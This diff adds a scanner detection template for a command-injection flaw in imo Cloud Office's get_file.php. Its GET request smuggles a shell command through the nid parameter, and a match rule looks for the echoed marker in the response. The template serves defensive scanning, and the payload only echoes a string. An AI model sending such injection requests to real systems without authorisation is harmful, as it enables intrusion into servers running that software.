@@ -1,0 +1,57 @@
+Checked: false
+Id: 0
+VulnIde: vuln-conv2-awp-imo-getfile-rce
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: "/file/NDisk/get_file.php?cid=1&nid=%3Becho%20ts7f3a9c2e8b1d4p6%3B"
+    Headers: ''
+    PostData: ''
+    AdditionalParams: ''
+    Remark: "nid 参数拼接进 exec 的 ls 命令，输出回显在 JSON 中"
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains
+    Content: |-
+      ts7f3a9c2e8b1d4p6
+    Logic: ''
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 85
+Author: TestSecScan
+CweId: CWE-78
+CvssScore: '9.8'
+Fingerprint: imo云办公室
+Lang:
+  - php
+Tags:
+  - rce
+TagStatus: auto
+TagSource: auto
+CvssVector: "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H"
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: imo云办公室 get_file.php 远程命令执行漏洞
+    Description: |
+      imo 云办公室 /file/NDisk/get_file.php 将 cid/nid 拼接进 exec 执行的 ls 命令，nid 可注入任意命令，输出以 JSON 回显。
+      判定依据：payload 仅执行 echo 固定标记（只读），响应 JSON 中出现标记即证明命令执行。
+      已知边界：exec 输出被丢弃的异常配置不命中。
+    Solution: |
+      对 cid/nid 参数做整数强校验；升级官方补丁。
+  en:
+    Name: imo Cloud Office get_file.php RCE
+    Description: |
+      get_file.php concatenates cid/nid into an exec() ls command; nid allows command injection with JSON-echoed output. Detection: the payload only echoes a fixed marker; its presence in the response proves execution.
+      Known limits: deployments discarding exec output do not hit.
+    Solution: |
+      Cast cid/nid to integers; apply patches.
